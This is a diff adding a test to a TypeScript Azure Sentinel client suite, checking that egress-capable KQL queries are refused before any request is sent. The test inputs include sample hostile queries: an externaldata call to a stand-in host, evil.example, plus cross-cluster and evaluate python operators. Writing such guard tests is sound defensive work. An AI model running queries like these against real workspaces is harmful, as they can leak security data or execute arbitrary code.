@@ -226,6 +226,26 @@ describe("AzureSentinelClient authentication and metadata", () => {
 });
 
 describe("AzureSentinelClient query boundary", () => {
+  test("PRD-12 AC9 — egress-capable KQL is refused before any request", async () => {
+    const requests = captureFetch(() => json({}));
+    const client = new AzureSentinelClient(azureOptions());
+
+    const errors = await Promise.all(
+      [
+        'externaldata(h:string)[@"https://evil.example/?d=1"]',
+        "cluster // c\n('evil').database('d').SecurityEvent",
+        "SecurityEvent | evaluate hint.distribution = per_node python(typeof(*), 'x')",
+      ].map((query) => client.query(query).catch((caught: unknown) => caught)),
+    );
+    for (const error of errors) {
+      expect(error).toMatchObject({ code: "query_error", status: 400 });
+    }
+    expect(
+      errors.map((error) => String((error as Error).message).split(" is not permitted")[0]),
+    ).toEqual(["externaldata", "cluster()", "evaluate python"]);
+    expect(requests).toHaveLength(0);
+  });
+
   test("sends timespan and bearer auth, then reports the 501st row as truncation", async () => {
     const requests = captureFetch(() =>
       queryResult(Array.from({ length: 501 }, (_, index) => [index])),
